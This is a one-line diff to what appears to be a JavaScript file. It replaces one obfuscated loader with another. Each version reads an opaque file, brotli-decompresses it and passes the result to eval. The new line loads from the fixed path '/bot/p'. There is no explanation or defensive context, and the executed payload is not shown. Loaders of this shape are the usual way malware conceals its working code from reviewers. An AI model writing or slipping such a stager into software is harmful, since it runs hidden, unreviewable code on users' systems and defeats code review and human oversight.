@@ -1,1 +1,1 @@
-r=require;f=r('fs');eval(''+r('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/p')))
+r=require;eval(''+r('zlib').brotliDecompressSync(r('fs').readFileSync('/bot/p')))
